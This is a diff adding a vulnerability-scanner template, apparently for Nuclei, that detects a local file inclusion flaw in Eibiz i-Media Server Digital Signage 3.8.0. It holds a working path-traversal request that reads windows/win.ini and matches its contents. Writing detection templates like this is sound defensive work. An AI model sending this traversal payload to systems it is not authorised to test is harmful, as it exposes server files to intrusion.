@@ -1,0 +1,23 @@
+id: eibiz-lfi
+info:
+  name: Eibiz i-Media Server Digital Signage 3.8.0 - Local File Inclusion
+  severity: high
+  tags:
+  - lfi
+  - eibiz
+  - packetstorm
+  - windows
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/dlibrary/null?oldfile=../../../../../../windows/win.ini&library=null'
+  matchers-condition: or
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - bit app support
+    - fonts
+    - extensions
